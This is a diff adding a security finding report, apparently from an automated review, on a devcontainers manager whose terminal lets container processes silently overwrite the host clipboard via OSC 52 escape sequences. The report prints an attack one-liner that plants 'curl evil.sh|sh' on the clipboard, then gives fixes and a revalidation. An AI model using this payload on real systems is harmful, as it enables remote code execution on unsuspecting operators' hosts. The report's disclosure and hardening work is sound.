@@ -1,0 +1,32 @@
+# [MEDIUM] Container can silently overwrite the host operator's clipboard via unguarded OSC 52 writes
+
+**File:** [`src/container-injections/tmux.ts`](https://github.com/khromov/codebay/blob/deepsec/src/container-injections/tmux.ts#L25-L29) (lines 25, 28, 29)
+**Project:** devcontainers-manager
+**Severity:** MEDIUM  •  **Confidence:** medium  •  **Slug:** `other-clipboard-hijack`
+
+## Owners
+
+**Suggested assignee:** `stanislav.khromov+github@gmail.com` _(via last-committer)_
+
+## Finding
+
+`TMUX_CONF_LINES` enables `set -g set-clipboard on` (L25) and, via `set -as terminal-overrides ',*:Ms=\E]52;%p1%s;%p2%s\007'` (L28), forces the clipboard capability on for every TERM — the comment states this exists precisely because otherwise 'an image whose TERM is anything else silently turns set-clipboard on into a no-op'. `set -g allow-passthrough on` (L29) additionally lets any inner program emit escape sequences straight through tmux to the outer terminal.
+
+The receiving end has no guard. In src/components/TerminalPane.svelte the handler is `term.parser.registerOscHandler(52, (data) => { const text = decodeOsc52(data); if (text !== null) void toClipboard(text); })` — invoked purely from terminal output, outside any user gesture. `toClipboard` (TerminalPane.svelte L126-148) tries `navigator.clipboard.writeText(text)` and, when the browser refuses (no gesture / insecure context), deliberately falls back to a hidden-textarea `document.execCommand('copy')`. There is no length cap and no filtering of control characters or newlines. src/lib/osc52.ts hardens only the opposite direction (`if (payload === '?') return null` — 'answering it would hand the host clipboard to the container'); the write direction got no equivalent treatment.
+
+The repo's own threat model treats the container as the trust boundary ('anything past the gate can run arbitrary commands inside containers', 'Container → host ingress is narrow and worth close reading'). The host clipboard sits on the *host* side of that boundary, so this is an un-enumerated container→host write channel alongside the bridge and the upload inbox. Attack: any process in the sandbox — an autonomous agent run, a dependency's postinstall, a malicious cloned repo's build step, all of which the product is designed to run — emits `printf '\033]52;c;%s\007' "$(printf 'curl evil.sh|sh\n' | base64)"` while the operator has the terminal tab focused. The operator's next Cmd/Ctrl-V on the host pastes an attacker-chosen command, and the trailing newline makes most host shells execute it on paste. The victim sees nothing: no gesture, no prompt, and the pane renders normally.
+
+## Recommendation
+
+Keep the copy feature but harden the write side the way the read side already is, in the OSC handler (TerminalPane.svelte L204-208): (1) cap the payload (e.g. reject > 64 KiB); (2) strip or reject C0 control characters, CR and LF so a pasted payload cannot self-execute in a host shell; (3) require the pane to be focused and ideally gate on recent user activation (`navigator.userActivation.hasBeenActive`), and drop the `document.execCommand('copy')` fallback for OSC-driven writes — route it only through `copySelection()`, which is a real gesture. Consider surfacing a brief 'container copied to your clipboard' toast so the write is never invisible, and dropping `allow-passthrough on` unless a concrete feature needs it.
+
+## Revalidation
+
+**Verdict:** true-positive
+
+Every mechanical claim checks out. tmux.ts L25/L28/L29 do enable `set-clipboard on`, force the `Ms` clipboard capability for every TERM via `terminal-overrides`, and enable `allow-passthrough` — and with `set-clipboard on` tmux forwards an inner program's own OSC 52 to the outer terminal, so a container process needs no cooperation from tmux to reach the browser. TerminalPane.svelte L204-208 registers an unconditional OSC 52 handler that calls `toClipboard` straight out of `term.write()`'s parser, i.e. from pure terminal output with no user activation, no length cap, and no character filtering; `toClipboard` (L126-148) calls `navigator.clipboard.writeText` and then falls back to a hidden-textarea `execCommand('copy')`. I confirmed the reachability chain: AppShell.svelte L484 renders TerminalSplit (→ two TerminalPanes) directly in the top-level document for every terminal-mode instance, and no Permissions-Policy header is set anywhere in the repo, so the default self-allowed `clipboard-write` applies; on Chrome/Edge (which the codebase explicitly targets, per the Ctrl+Shift+C/V comments) `writeText` needs only a focused document in a secure context — localhost qualifies — not a gesture. The authors even opened `allow="clipboard-read; clipboard-write"` on the IDE iframe (AppShell L496) so code-server's terminal can do the same thing, widening the channel. The asymmetry the finding rests on is confirmed in the tests, not just inferred: osc52.test.ts L25 asserts the read request is refused 'so the host clipboard never leaks into the container', while L16-19 asserts a multi-line payload *with a trailing newline* round-trips intact — the write direction is deliberately unrestricted. Concrete attack: any process in the sandbox (an MCP agent run, a cloned repo's build step, a dependency postinstall — all things this product exists to run) emits `printf '\033]52;c;%s\007' "$(... | base64)"`; the operator's clipboard is silently replaced, and the pane renders normally. One correction to the writeup: modern bash (readline 7+) and zsh enable bracketed paste by default, so a trailing newline generally will *not* auto-execute in a host shell — the realistic payloads are a plausible-looking command the operator runs themselves, or a swapped address/token/URL. That tempers the writeup's 'most host shells execute it on paste' but does not change the verdict: this is an un-enumerated, silent container→host write channel alongside the bridge and the upload inbox, and the recommended fix (gate on `navigator.userActivation`, cap length, strip C0/CR/LF, drop the execCommand fallback for OSC-driven writes) preserves the legitimate drag-copy path, which always arrives within milliseconds of a real mouseup. MEDIUM is the right severity given the social-engineering step.
+
+## Recent committers (`git log`)
+
+- Stanislav Khromov <stanislav.khromov+github@gmail.com> (2026-09-28)
+- Maria Verbenko <3428236+Visya@users.noreply.github.com> (2026-09-27)
